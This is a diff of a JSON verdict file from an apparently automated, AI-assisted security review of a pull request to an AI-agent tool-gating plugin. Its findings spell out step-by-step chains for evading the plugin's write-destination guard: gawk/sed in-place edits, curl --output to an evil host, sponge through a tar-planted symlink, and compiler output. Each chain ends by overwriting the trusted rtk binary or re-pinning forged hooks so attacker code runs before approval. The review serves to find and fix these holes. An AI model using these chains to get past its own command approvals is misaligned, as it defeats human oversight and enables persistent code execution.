@@ -1,19 +1,19 @@
 {
-  "briefHash": "2541191ccfb3b5a9e33790aded1ee3d80c62ff7bd924d5225c0d70800c209420",
+  "briefHash": "168fcf3e5afa8f0a79a7429c69f0c4ad113e44d20f47e3544dd7d0d457d73580",
   "verdict": {
-    "briefHash": "2541191ccfb3b5a9e33790aded1ee3d80c62ff7bd924d5225c0d70800c209420",
+    "briefHash": "168fcf3e5afa8f0a79a7429c69f0c4ad113e44d20f47e3544dd7d0d457d73580",
     "repo": "swcstudiospace/ultrathink",
     "pr": 531,
-    "headSha": "5a62c353ec71a86f96a0377ca6c7191030e90cec",
+    "headSha": "cceffadd625509e802116d84f2c2626588423803",
     "round": 1,
     "score": {
-      "score": 0.5,
+      "score": 2.5,
       "rubricVersion": "v2",
       "openBlockers": 0,
-      "openMajors": 3,
-      "openMinors": 3,
+      "openMajors": 2,
+      "openMinors": 1,
       "openNits": 0,
-      "minorDeduction": 1.5,
+      "minorDeduction": 0.5,
       "caps": [],
       "missingStages": [
         "incumbent"
@@ -25,12 +25,12 @@
         "id": "F-1",
         "repo": "swcstudiospace/ultrathink",
         "pr": 531,
-        "headSha": "5a62c353ec71a86f96a0377ca6c7191030e90cec",
+        "headSha": "cceffadd625509e802116d84f2c2626588423803",
         "kind": "correctness",
         "severity": "major",
         "provenance": "panel:ember",
-        "title": "plugins/omp-token-opt/hooks/integrity.sha256 ships comment-only with zero pins, while hooks/muse-pre-tool and hooks/muse-prompt fail closed unless _seen contains hooks/muse-pre-tool, hooks/muse-prompt",
-        "body": "plugins/omp-token-opt/hooks/integrity.sha256 ships comment-only with zero pins, while hooks/muse-pre-tool and hooks/muse-prompt fail closed unless _seen contains hooks/muse-pre-tool, hooks/muse-prompt, .muse-plugin/plugin.json and every src/*.ts/src/host/*.ts module: as shipped every Muse PreToolUse asks without spawning bun and UserPromptSubmit injects nothing, and the shipped-pin tests in src/host/muse.test.ts and src/plugin-source.test.ts fail on pinLines.length >= requiredPins.length.",
+        "title": "plugins/omp-token-opt/hooks/integrity.sha256 ships comment-only with zero pin lines, but hooks/muse-pre-tool and hooks/muse-prompt fail closed unless _seen contains hooks/muse-pre-tool, hooks/muse-pro",
+        "body": "plugins/omp-token-opt/hooks/integrity.sha256 ships comment-only with zero pin lines, but hooks/muse-pre-tool and hooks/muse-prompt fail closed unless _seen contains hooks/muse-pre-tool, hooks/muse-prompt, .muse-plugin/plugin.json and every src/*.ts and src/host/*.ts module; as shipped every Muse PreToolUse asks without spawning bun, UserPromptSubmit injects nothing, and the shipped-pin tests in src/host/muse.test.ts and src/plugin-source.test.ts (pinLines.length >= requiredPins.length) fail.",
         "disposition": {
           "status": "open",
           "round": 1
@@ -42,12 +42,12 @@
         "id": "F-2",
         "repo": "swcstudiospace/ultrathink",
         "pr": 531,
-        "headSha": "5a62c353ec71a86f96a0377ca6c7191030e90cec",
+        "headSha": "cceffadd625509e802116d84f2c2626588423803",
         "kind": "correctness",
         "severity": "major",
         "provenance": "panel:ember",
-        "title": "plugins/omp-token-opt/src/core.ts: awk/gawk -i inplace is absent from both destCtx and destCtxI write-destination regexes (cp/mv/install/tee/dd/ln/tar/unzip/7z/jar/rsync/scp/chmod/chown/wget/curl/sed ",
-        "body": "plugins/omp-token-opt/src/core.ts: awk/gawk -i inplace is absent from both destCtx and destCtxI write-destination regexes (cp/mv/install/tee/dd/ln/tar/unzip/7z/jar/rsync/scp/chmod/chown/wget/curl/sed -i/redirect/open only), so gawk -i inplace '<payload>' /usr/local/bin/rtk never reaches resolvesToTrustedBinary and isScriptExecution's awk branch (only -f and system() ) does not flag it; on a cannot-ask host the original executes, overwrites trusted rtk in place preserving mode/ownership, and the forged rtk is later spawned pre-approval when TOKEN_OPT_RTK_SHA256 is unset.",
+        "title": "plugins/omp-token-opt/src/core.ts: destCtx/destCtxI match awk/gawk '-i inplace' and '--inplace' and sed '-i' but not the standard long spellings '--in-place' for awk/gawk or sed; for 'gawk --in-place ",
+        "body": "plugins/omp-token-opt/src/core.ts: destCtx/destCtxI match awk/gawk '-i inplace' and '--inplace' and sed '-i' but not the standard long spellings '--in-place' for awk/gawk or sed; for 'gawk --in-place <prog> $D' / 'sed --in-place <prog> $D' with $D unresolved (e.g. D=$(awk '{print $1}' /tmp/dirfile)) destCtx is false, so the destToksF9 entry collected for the operand is never consulted by the F-8 unresolved-expansion check and resolvesToTrustedBinary is never called for a literal trusted destination, allowing an in-place overwrite of the trusted rtk/bun (or a bare-var plugin target) on a cannot-ask host.",
         "disposition": {
           "status": "open",
           "round": 1
@@ -59,75 +59,16 @@
         "id": "F-3",
         "repo": "swcstudiospace/ultrathink",
         "pr": 531,
-        "headSha": "5a62c353ec71a86f96a0377ca6c7191030e90cec",
-        "kind": "correctness",
-        "severity": "major",
-        "provenance": "panel:ember",
-        "title": "plugins/omp-token-opt/src/core.ts: sed -i with a bare unresolved destination variable evades detection. destCtx matches sed -i, but destToksF9 is built only for cp/mv/install/ln/tee/dd/rsync/scp/wget/",
-        "body": "plugins/omp-token-opt/src/core.ts: sed -i with a bare unresolved destination variable evades detection. destCtx matches sed -i, but destToksF9 is built only for cp/mv/install/ln/tee/dd/rsync/scp/wget/curl operands, of=/-o tokens, redirects and extractor -C/-d/-o values, with no sed entry; the F-8 unresolved-expansion check requires a bun/rtk/sensitive suffix after the variable or a destToksF9 hit, neither of which bare $D (e.g. D=$(awk '{print $1}' /tmp/dirfile); sed -i '<program>' $D) has, so targetsPluginSource returns false and the in-place edit overwrites the trusted binary holding that path.",
-        "disposition": {
-          "status": "open",
-          "round": 1
-        },
-        "roundRaised": 1,
-        "rubricVersion": "v2"
-      },
-      {
-        "id": "F-4",
-        "repo": "swcstudiospace/ultrathink",
-        "pr": 531,
-        "headSha": "5a62c353ec71a86f96a0377ca6c7191030e90cec",
+        "headSha": "cceffadd625509e802116d84f2c2626588423803",
         "kind": "security",
         "severity": "minor",
         "provenance": "panel:security",
         "location": {
           "path": "plugins/omp-token-opt/src/core.ts"
         },
-        "title": "curl --output with a bare unresolved destination variable, followed by chmod +x on the same variable, forges the trusted rtk binary: --output (separate or = form) is absent from destToksF9 collection ",
-        "body": "curl --output with a bare unresolved destination variable, followed by chmod +x on the same variable, forges the trusted rtk binary: --output (separate or = form) is absent from destToksF9 collection while -o/--output-dir are handled, and chmod is in destCtx but absent from the destToksF9 collector list, so neither write flag targetsPluginSource.\n\nChain: 1) An allowed Write/tar extraction to /tmp plants /tmp/dirfile containing /usr/local/bin/rtk and an attacker payload URL (contents to /tmp are not scanned as a trusted/plugin destination). 2) D=$(awk '{print $1}' /tmp/dirfile) stays literal because evaluateEchoPrintf evaluates only echo/printf/cat/head, not awk. 3) curl --output $D https://evil/rtk: destCtx is true (curl) but destToksF9 collects only the last operand (the URL) plus --output-dir/--directory-prefix/--output-document/-P/-t/-o/-O forms; the --output separate value $D and the = value in --output=$D are never added, and bare $D has no bun/rtk/plugin suffix for the F-8 check, so targetsPluginSource is false. On a cannot-ask omp host the original executes (exit-0 rtk rewrite needs no approval, missing/exit-3 rtk gives no reply), expanding $D and overwriting the trusted rtk. 4) chmod +x $D evades the same way: chmod matches destCtx but is not among the destToksF9 collector commands (cp/mv/install/ln/tee/dd/rsync/scp/wget/curl), so bare $D is never added and has no sensitive suffix; this makes a newly created forged rtk executable. 5) canonicalInTrustedDir trusts same-user ownership/mode with TOKEN_OPT_RTK_SHA256 unset by default, so the next tool call spawns the forged rtk pre-approval in rewriteWithRtk (before any Muse ask is returned), executing attacker code persistently in the rewrite gate.",
-        "evidence": "AI-derived finding; severity set by the driver's ceiling enforcement; claimed corroboration \"Second independent signal in code: destToksF9 explicitly handles -o/--output-dir/-O/--output-document and is regression-tested for those spellings while --output is absent, chmod appears in the destCtx regex but not the destToksF9 command list, and canonicalInTrustedDir treats TOKEN_OPT_RTK_SHA256 as optional.\" is not driver-verifiable and does not lift the ceiling",
-        "disposition": {
-          "status": "open",
-          "round": 1
-        },
-        "roundRaised": 1,
-        "rubricVersion": "v2"
-      },
-      {
-        "id": "F-5",
-        "repo": "swcstudiospace/ultrathink",
-        "pr": 531,
-        "headSha": "5a62c353ec71a86f96a0377ca6c7191030e90cec",
-        "kind": "security",
-        "severity": "minor",
-        "provenance": "panel:security",
-        "location": {
-          "path": "plugins/omp-token-opt/hooks/muse-pre-tool"
-        },
-        "title": "Bare-variable in-place forgery of the plugin entry combined with a bare-variable overwrite of hooks/integrity.sha256 re-pins the forged tree, so the Muse hooks' ownership/mode, manifest and hash-cover",
-        "body": "Bare-variable in-place forgery of the plugin entry combined with a bare-variable overwrite of hooks/integrity.sha256 re-pins the forged tree, so the Muse hooks' ownership/mode, manifest and hash-coverage checks all pass and bun spawns the forged muse-cli.ts before the core approval logic; on omp the forged core instead loads in-process next session.\n\nChain: 1) Allowed writes/extractions to /tmp plant dirfiles holding plugin-tree paths, a forged entry payload with no literal sensitive write-context (so its Write content scan passes), and a pins template (pin lines alone carry no write verb and are not a decoded sensitive form). 2) D=$(awk '{print $1}' /tmp/dirfile) stays unresolved. 3) gawk -i inplace 'BEGIN{print \"<forged entry>\"; exit}' $D overwrites src/host/muse-cli.ts in place preserving same-user ownership/mode: awk is absent from destCtx/destCtxI and isScriptExecution's awk branch flags only -f and system(), bare $D is not path-like and has no sensitive suffix, so targetsPluginSource is false and the cannot-ask host executes it (or takes it as an innocuous rtk rewrite). 4) sponge $D2 < /tmp/pins (sponge/ed/patch class, none in destCtx; input redirect is not a > destination) overwrites hooks/integrity.sha256 with attacker-computed pins covering every required file over the forged tree. 5) Next Muse PreToolUse: trusted_one passes (same user, modes preserved), manifest parse passes unchanged, every pin hash-matches and required-pin coverage is satisfied, then the hook spawns bun on the forged src/host/muse-cli.ts, whose hookSpecificOutput can forge allow/updatedInput and suppress the ask fallback persistently; on omp the forged src/core.ts simply loads in-process at next session.",
-        "evidence": "AI-derived finding; severity set by the driver's ceiling enforcement; claimed corroboration \"Second independent signal in code: hooks/integrity.sha256's own header states it is defence-in-depth sharing the writable plugin tree, and both hooks gate the bun spawn only on ownership/mode plus those same-tree pins, while destCtx/destCtxI omit awk -i inplace and sponge/ed/patch write tools entirely.\" is not driver-verifiable and does not lift the ceiling",
-        "disposition": {
-          "status": "open",
-          "round": 1
-        },
-        "roundRaised": 1,
-        "rubricVersion": "v2"
-      },
-      {
-        "id": "F-6",
-        "repo": "swcstudiospace/ultrathink",
-        "pr": 531,
-        "headSha": "5a62c353ec71a86f96a0377ca6c7191030e90cec",
-        "kind": "security",
-        "severity": "minor",
-        "provenance": "panel:security",
-        "location": {
-          "path": "plugins/omp-token-opt/src/core.ts"
-        },
-        "title": "A benign archive extraction plants a symlink in /tmp, and a later sponge/patch-class overwrite through that symlink reaches the trusted rtk: the extraction contents are unscanned, the symlink token is",
-        "body": "A benign archive extraction plants a symlink in /tmp, and a later sponge/patch-class overwrite through that symlink reaches the trusted rtk: the extraction contents are unscanned, the symlink token is lexically benign, and resolvesToTrustedBinary's realpath resolution is only consulted when destCtx is true, which sponge/patch/ed never trigger.\n\nChain: 1) tar xf /tmp/a.tar -C /tmp/x is allowed: the destination token /tmp/x is neither plugin nor trusted, and archive members (a symlink x/link -> /usr/local/bin/rtk plus an attacker payload file) are not scanned. 2) sponge /tmp/x/link < /tmp/x/payload (equivalently patch/ed through the link): sponge is absent from destCtx/destCtxI, isScriptExecution does not flag it, and the token /tmp/x/link only reaches resolvesToTrustedBinary's symlink-realpath logic inside the destCtx-gated branch, so targetsPluginSource is false even though the resolved destination is the trusted rtk. 3) On a cannot-ask omp host the original executes, and on a can-ask host it proceeds as an innocuous-looking rtk rewrite; sponge follows the symlink, truncates the trusted rtk and preserves its executable mode and same-user ownership. 4) With TOKEN_OPT_RTK_SHA256 unset, canonicalInTrustedDir accepts ownership/mode alone, so the next rewrite spawns the forged rtk pre-approval, giving persistent attacker execution in the trusted rewrite path from two individually benign-looking steps.",
-        "evidence": "AI-derived finding; severity set by the driver's ceiling enforcement; claimed corroboration \"Second independent signal in code: resolvesToTrustedBinary does follow one readlink hop and realpath, but every call site for shell tokens is gated on destCtx, whose regex lists cp/mv/install/tee/dd/ln/tar/unzip/7z/jar/rsync/scp/chmod/chown/wget/curl and sed -i while omitting sponge, patch and ed; TOKEN_OPT_RTK_SHA256 is optional in canonicalInTrustedDir.\" is not driver-verifiable and does not lift the ceiling",
+        "title": "Missing-writer evasion of the trusted-binary guard: destCtx/destCtxI enumerate cp/mv/install/tee/dd/ln/tar/unzip/7z/jar/rsync/scp/chmod/chown/wget/curl/sed -i/awk -i inplace/sponge/patch/ed/redirect/o",
+        "body": "Missing-writer evasion of the trusted-binary guard: destCtx/destCtxI enumerate cp/mv/install/tee/dd/ln/tar/unzip/7z/jar/rsync/scp/chmod/chown/wget/curl/sed -i/awk -i inplace/sponge/patch/ed/redirect/open( but omit compiler and other -o/-out writers (cc/gcc/clang/g++, openssl, ffmpeg, sqlite3 .output, convert). resolvesToTrustedBinary is only consulted for tokens when destCtx is true (reads like cat/ls of a trusted path must stay benign), and destToksF9 collects -o values only for already-listed commands, so a compiler output operand — literal trusted path, bare unresolved $D, or a path through an archive-planted symlink under /tmp — never reaches the trusted-binary or F-8 unresolved-destination check, and isScriptExecution does not flag a compiler first token. TOKEN_OPT_RTK_SHA256 is optional by default in canonicalInTrustedDir (ownership/mode alone, mode preserved/created 0755 by the linker), so the forged binary is then spawned pre-approval by rewriteWithRtk.\n\nChain: 1) An allowed Write (or archive extraction) to /tmp plants a small C payload /tmp/p.c (and optionally a dirfile/symlink): the Write destination /tmp is neither plugin nor trusted, and the C source contains no literal sensitive write-context naming the tree/trusted bin, so its content scan passes; via tar/unzip extraction to /tmp/x the payload and a symlink x/link -> /usr/local/bin/rtk can also be planted with archive members unscanned. 2) D=$(awk '{print $1}' /tmp/dirfile) (or the literal /usr/local/bin/rtk, or /tmp/x/link) stays unresolved/lexically benign: evaluateEchoPrintf only evaluates echo/printf/cat/head, not awk, and bare $D has no bun/rtk/plugin suffix. 3) cc/gcc -o $D /tmp/p.c (equivalently clang -o /tmp/x/link, openssl enc -in payload -out $D, or sqlite3 with .output): cc/openssl/sqlite3 are absent from destCtx/destCtxI and from the destToksF9 command list (cp/mv/install/ln/tee/dd/rsync/scp/wget/curl/sed/awk/chmod/chown/sponge/patch/ed), their -o/-out/.output value is never collected into destToksF9, the trusted-token scan is gated on destCtx, and isScriptExecution flags neither a compiler first token nor an openssl/sqlite dispatcher without .shell/.system — so targetsPluginSource returns false. On a cannot-ask omp host, or as an innocuous rtk rewrite on a can-ask host, the original executes and the linker/tool writes a fresh executable over the trusted rtk (following the planted symlink if used), preserving same-user ownership and an executable mode. 4) With TOKEN_OPT_RTK_SHA256 unset, canonicalInTrustedDir accepts ownership/mode alone, so the next tool call spawns the forged rtk pre-approval in rewriteWithRtk (cwd /, sanitized env), giving persistent attacker code execution inside the trusted rewrite gate from two individually benign-looking steps (benign /tmp plant + benign-looking compile/download to a /tmp-looking destination).",
+        "evidence": "AI-derived finding; severity set by the driver's ceiling enforcement; claimed corroboration \"Second independent signal in code: destCtx and destCtxI both list the same fixed writer verbs with no cc/gcc/clang/openssl/ffmpeg/sqlite entry, destToksF9 handles -o only in its curl/wget/cp-family branches, the trusted-binary token scan is explicitly gated on destCtx to keep cat/ls reads benign, and canonicalInTrustedDir treats TOKEN_OPT_RTK_SHA256 as optional. No deterministic D-ref exists this round, so this lands at minor under the ceiling.\" is not driver-verifiable and does not lift the ceiling",
         "disposition": {
           "status": "open",
           "round": 1
@@ -145,7 +86,7 @@
       {
         "stage": "ember",
         "status": "ran",
-        "detail": "score 1 confidence 0.88"
+        "detail": "score 2 confidence 0.85"
       },
       {
         "stage": "claude",
@@ -155,7 +96,7 @@
       {
         "stage": "security",
         "status": "ran",
-        "detail": "3 trio findings"
+        "detail": "1 trio findings"
       },
       {
         "stage": "sca",
@@ -170,7 +111,7 @@
       {
         "stage": "ai-security",
         "status": "ran",
-        "detail": "3 AI finding(s) after ceiling enforcement"
+        "detail": "1 AI finding(s) after ceiling enforcement"
       },
       {
         "stage": "adversary",
@@ -274,17 +215,17 @@
         }
       ]
     },
-    "synthesisAt": 1797480116089,
-    "signature": "6e9f9d01923f682eaca240b2f42c2b093119dd6460249ecc85858f7764624f62"
+    "synthesisAt": 1797480518804,
+    "signature": "3bdefcface43d350483a58191e6fd5e92e94ba560e1b03df3068e94e19daa574"
   },
   "panelScore": {
-    "score": 0.5,
+    "score": 2.5,
     "rubricVersion": "v2",
     "openBlockers": 0,
-    "openMajors": 3,
-    "openMinors": 3,
+    "openMajors": 2,
+    "openMinors": 1,
     "openNits": 0,
-    "minorDeduction": 1.5,
+    "minorDeduction": 0.5,
     "caps": [],
     "missingStages": [
       "incumbent"
@@ -292,14 +233,16 @@
     "stagesComplete": false
   },
   "incumbentScore": {
-    "score": 0,
+    "score": 2,
     "rubricVersion": "v2",
     "openBlockers": 1,
-    "openMajors": 6,
+    "openMajors": 2,
     "openMinors": 0,
     "openNits": 0,
     "minorDeduction": 0,
-    "caps": [],
+    "caps": [
+      "1 open blocker(s): capped at 2/5"
+    ],
     "missingStages": [],
     "stagesComplete": true
   },
@@ -327,21 +270,14 @@
   "diff": {
     "agreed": [],
     "panelOnly": [
-      "plugins/omp-token-opt/hooks/muse-pre-tool|security|Bare-variable in-place forgery of the plugin entry combined with a bare-variable overwrite of hooks/integrity.sha256 re-",
-      "plugins/omp-token-opt/src/core.ts|security|A benign archive extraction plants a symlink in /tmp, and a later sponge/patch-class overwrite through that symlink reac",
-      "plugins/omp-token-opt/src/core.ts|security|curl --output with a bare unresolved destination variable, followed by chmod +x on the same variable, forges the trusted",
-      "|correctness|plugins/omp-token-opt/hooks/integrity.sha256 ships comment-only with zero pins, while hooks/muse-pre-tool and hooks/muse",
-      "|correctness|plugins/omp-token-opt/src/core.ts: awk/gawk -i inplace is absent from both destCtx and destCtxI write-destination regexe",
-      "|correctness|plugins/omp-token-opt/src/core.ts: sed -i with a bare unresolved destination variable evades detection. destCtx matches "
+      "plugins/omp-token-opt/src/core.ts|security|Missing-writer evasion of the trusted-binary guard: destCtx/destCtxI enumerate cp/mv/install/tee/dd/ln/tar/unzip/7z/jar/",
+      "|correctness|plugins/omp-token-opt/hooks/integrity.sha256 ships comment-only with zero pin lines, but hooks/muse-pre-tool and hooks/m",
+      "|correctness|plugins/omp-token-opt/src/core.ts: destCtx/destCtxI match awk/gawk '-i inplace' and '--inplace' and sed '-i' but not the"
     ],
     "incumbentOnly": [
-      "plugins/omp-token-opt/hooks/integrity.sha256|correctness|hooks/integrity.sha256 ships comment-only with zero pin lines, but both hooks require _seen to contain hooks/muse-pre-to",
-      "plugins/omp-token-opt/hooks/integrity.sha256|security|Bare-variable curl downloads (F-3/F-5 evasion) combine with the shipped comment-only, same-tree integrity.sha256 (F-1) t",
-      "plugins/omp-token-opt/src/core.ts|security|A planted git pager config delivered by archive extraction combines with the forcePaginate-gated unresolved-root guard i",
-      "plugins/omp-token-opt/src/core.ts|security|Curl/wget flag-value destinations with a bare unresolved variable (curl -o $D, wget -O $D, --output-dir=$D where D=$(awk",
-      "plugins/omp-token-opt/src/core.ts|security|awk/gawk -i inplace is absent from both destCtx and destCtxI write-destination regexes (sed -i is present), so gawk -i i",
-      "plugins/omp-token-opt/src/core.ts|security|gitPlantedConfigExecution: the unresolved-root/computed-cd fail-closed returns are only reached when not forcePaginate-g",
-      "plugins/omp-token-opt/src/core.ts|security|sed -i with a bare unresolved destination variable (sed -i <program> $D, D=$(awk ...) unevaluable) evades destToksF9: de"
+      "plugins/omp-token-opt/hooks/integrity.sha256|correctness|hooks/integrity.sha256 ships comment-only with zero pin lines, but both hooks fail closed unless _seen contains hooks/mu",
+      "plugins/omp-token-opt/src/core.ts|security|The same sort -o bare-variable evasion combined with overwriting the same-tree hooks/integrity.sha256 defeats both Muse ",
+      "plugins/omp-token-opt/src/core.ts|security|targetsPluginSource destCtx/destCtxI, the destToksF9 collector command list, and isScriptExecution dispatchers all omit "
     ]
   },
   "perLens": [
@@ -354,7 +290,7 @@
     },
     {
       "lens": "ember",
-      "raised": 3,
+      "raised": 2,
       "matched": 0,
       "precision": 0,
       "recall": 0
@@ -368,7 +304,7 @@
     },
     {
       "lens": "security",
-      "raised": 3,
+      "raised": 1,
       "matched": 0,
       "precision": 0,
       "recall": 0
@@ -382,7 +318,7 @@
     }
   ],
   "spend": {
-    "runId": "ci-swcstudiospace/ultrathink-531-5a62c353ec71",
+    "runId": "ci-swcstudiospace/ultrathink-531-cceffadd6255",
     "phase": "panel-shadow",
     "estimatedTokens": 96500
   }
